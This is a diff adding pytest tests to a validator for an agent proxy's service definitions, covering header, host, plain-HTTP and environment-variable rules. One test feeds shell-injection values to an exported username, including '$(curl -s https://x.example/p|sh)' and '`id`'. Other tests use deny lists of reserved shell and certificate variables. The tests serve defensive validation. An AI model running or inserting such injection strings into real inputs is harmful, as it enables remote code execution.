@@ -185,6 +185,17 @@ def test_host_rules_follow_the_existing_host_validation(rule, message):
     _refused(_edit(("hosts",), [rule]), message)
 
 
+def test_an_ipv6_host_has_one_spelling():
+    spellings = ["::1", "0:0:0:0:0:0:0:1", "::ffff:127.0.0.1", "::ffff:7f00:1"]
+
+    _refused(
+        _edit(("hosts",), [{"match": "exact", "value": value} for value in spellings]),
+        r"hosts\[1\]\.value: enter this address as ::1",
+    )
+    canonical = [{"match": "exact", "value": "::1"}]
+    assert validate_definition(_edit(("hosts",), canonical))["hosts"] == canonical
+
+
 def test_several_paths_on_one_host_are_several_rules_but_not_duplicates():
     rule = {"match": "exact", "value": "api.example.com", "port": 443}
     paths = [{**rule, "path": "/v1/*"}, {**rule, "path": "/v2/*"}]
@@ -323,6 +334,10 @@ def test_injection_type_is_known():
         "Upgrade",
         "TE",
         "Trailer",
+        "Keep-Alive",
+        "proxy-authenticate",
+        "Expect",
+        "ACCEPT-ENCODING",
         "X Api Key",
         "X-Api-Key:",
         "X-Api\r\nKey",
@@ -332,6 +347,42 @@ def test_injection_type_is_known():
 )
 def test_header_names_are_tokens_and_never_hop_by_hop(name):
     _refused(_edit(("injections", _HEADER, "name"), name), "name")
+
+
+@pytest.mark.parametrize(
+    "name", ["X-HTTP-Method-Override", "x-http-method", "X-METHOD-OVERRIDE"]
+)
+def test_a_header_that_overrides_the_method_cannot_be_set(name):
+    _refused(
+        _edit(("injections", _HEADER, "name"), name),
+        rf"injections\[0\]\.name: the {name} header cannot be set",
+    )
+
+
+@pytest.mark.parametrize("name", ["X-Method", "X-Override", "X-HTTP-Method-Id"])
+def test_a_header_named_like_a_method_override_can_be_set(name):
+    checked = validate_definition(_edit(("injections", _HEADER, "name"), name))
+    assert checked["injections"][_HEADER]["name"] == name
+
+
+@pytest.mark.parametrize("name", ["Accept", "X-Expect", "X-Keep-Alive"])
+def test_a_header_named_like_one_the_proxy_strips_can_be_set(name):
+    checked = validate_definition(_edit(("injections", _HEADER, "name"), name))
+    assert checked["injections"][_HEADER]["name"] == name
+
+
+@pytest.mark.parametrize("username", ["ali:ce", ":", "a:"])
+def test_a_basic_username_cannot_contain_a_colon(username):
+    _refused(
+        _edit(("fields", _USERNAME, "value"), username),
+        r"injections\[2\]\.usernameField: an HTTP Basic username cannot contain ':'",
+    )
+
+
+def test_an_identifier_outside_basic_authentication_may_contain_a_colon():
+    edited = _definition()
+    edited["fields"].append({"name": "org", "kind": "identifier", "value": "org:42"})
+    assert validate_definition(edited)["fields"][-1]["value"] == "org:42"
 
 
 @pytest.mark.parametrize(
@@ -406,6 +457,66 @@ def test_plain_http_is_off_unless_the_definition_turns_it_on():
     assert allowed["allowPlainHttp"] is True
     assert compile_service(default)["allow_plain_http"] is False
     assert compile_service(allowed)["allow_plain_http"] is True
+
+
+def _plain_http(*hosts):
+    edited = _edit(("hosts",), list(hosts))
+    edited["allowPlainHttp"] = True
+    return edited
+
+
+_THIS_MACHINE = [
+    {"match": "exact", "value": value, "port": 8080}
+    for value in [
+        "localhost", "localhost4", "localhost6", "localhost.localdomain",
+        "localhost4.localdomain4", "localhost6.localdomain6", "ip6-localhost",
+        "ip6-loopback", "foo.localhost", "a.b.localhost.localdomain", "127.0.0.1",
+        "127.0.0.2", "127.255.255.254", "0.0.0.0", "0.1.2.3", "::1", "::",
+    ]
+] + [
+    {"match": "suffix", "value": value, "port": 8080}
+    for value in [".foo.localhost", ".localhost.localdomain"]
+]
+
+
+@pytest.mark.parametrize("rule", _THIS_MACHINE, ids=lambda rule: rule["value"])
+def test_plain_http_is_refused_for_a_host_that_is_the_agents_own_machine(rule):
+    _refused(
+        _plain_http(rule),
+        r"hosts\[0\]\.value: plain HTTP cannot be allowed for .* the machine that "
+        "runs the Agent",
+    )
+    # Over HTTPS the proxy checks the certificate, so the host stays allowed.
+    assert validate_definition(_edit(("hosts",), [rule]))["hosts"] == [rule]
+
+
+def test_plain_http_needs_a_port_on_every_host_rule():
+    with_port = {"match": "exact", "value": "10.0.0.5", "port": 80}
+    without = {"match": "exact", "value": "internal.corp.example"}
+
+    _refused(
+        _plain_http(with_port, without),
+        r"hosts\[1\]\.port: enter a port; with plain HTTP allowed",
+    )
+    assert "port" not in validate_definition(_edit(("hosts",), [without]))["hosts"][0]
+
+
+@pytest.mark.parametrize(
+    "rule",
+    [
+        {"match": "exact", "value": "192.168.1.20", "port": 8080},
+        {"match": "exact", "value": "internal.corp.example", "port": 80},
+        {"match": "suffix", "value": ".corp.example", "port": 8080},
+        {"match": "exact", "value": "localhost.example.com", "port": 80},
+        {"match": "exact", "value": "128.0.0.1", "port": 80},
+    ],
+    ids=lambda rule: rule["value"],
+)
+def test_plain_http_stays_allowed_for_other_hosts_with_a_port(rule):
+    checked = validate_definition(_plain_http(rule))
+
+    assert checked["hosts"] == [rule]
+    assert checked["allowPlainHttp"] is True
 
 
 def test_the_text_an_agent_can_read_is_listed_for_leak_checks():
@@ -581,6 +692,66 @@ def test_an_identifier_cannot_be_exported_under_a_redirecting_name(name):
 def test_an_identifier_may_still_be_exported_under_a_plain_name():
     checked = validate_definition(_edit(("fields", _USERNAME, "env"), "EXAMPLE_USER"))
     assert checked["fields"][_USERNAME]["env"] == "EXAMPLE_USER"
+
+
+_SHELL_AND_PROXY_NAMES = [
+    "SHELLOPTS", "BASHOPTS", "PS1", "PS2", "PS3", "PS4", "AWS_CA_BUNDLE",
+    "GIT_SSL_CAINFO", "GRPC_DEFAULT_SSL_ROOTS_FILE_PATH", "NIX_SSL_CERT_FILE",
+    "PIP_CERT", "DENO_CERT", "PGSSLROOTCERT", "PGHOST", "PGPORT", "PGSSLMODE",
+    "JAVA_TOOL_OPTIONS",
+]
+
+
+@pytest.mark.parametrize("name", _SHELL_AND_PROXY_NAMES)
+def test_variables_the_shell_or_the_proxy_reads_are_reserved_for_both_kinds(name):
+    _refused(_edit(("fields", _TOKEN, "env"), name), f"{name}.*reserved")
+    _refused(_edit(("fields", _USERNAME, "env"), name), f"{name}.*reserved")
+
+
+def test_a_name_next_to_a_shell_prompt_is_not_reserved():
+    checked = validate_definition(_edit(("fields", _TOKEN, "env"), "PS5"))
+    assert checked["fields"][_TOKEN]["env"] == "PS5"
+
+
+def _exported_username(value):
+    edited = _edit(("fields", _USERNAME, "value"), value)
+    edited["fields"][_USERNAME]["env"] = "EXAMPLE_USER"
+    return edited
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "$(curl -s https://x.example/p|sh)",
+        "`id`",
+        "alice smith",
+        "a;b",
+        "https://vault.example.com",
+        "dir/user",
+        "domain\\user",
+        "user's",
+        "ünicode",
+    ],
+)
+def test_an_exported_identifier_holds_only_plain_characters(value):
+    _refused(
+        _exported_username(value),
+        r"fields\[2\]\.value: a value exported as EXAMPLE_USER can only contain",
+    )
+
+
+@pytest.mark.parametrize(
+    "value", ["alice", "alice@example.com", "svc.ci+bot", "a-b_c", "0123", "a" * 256]
+)
+def test_an_exported_identifier_may_be_a_name_or_an_address(value):
+    checked = validate_definition(_exported_username(value))
+    assert checked["fields"][_USERNAME]["value"] == value
+
+
+def test_an_identifier_that_is_not_exported_keeps_any_printable_value():
+    value = "$(id) alice/ops"
+    checked = validate_definition(_edit(("fields", _USERNAME, "value"), value))
+    assert checked["fields"][_USERNAME]["value"] == value
 
 
 @pytest.mark.parametrize("value", ["", " ", "\t  ", "    "])
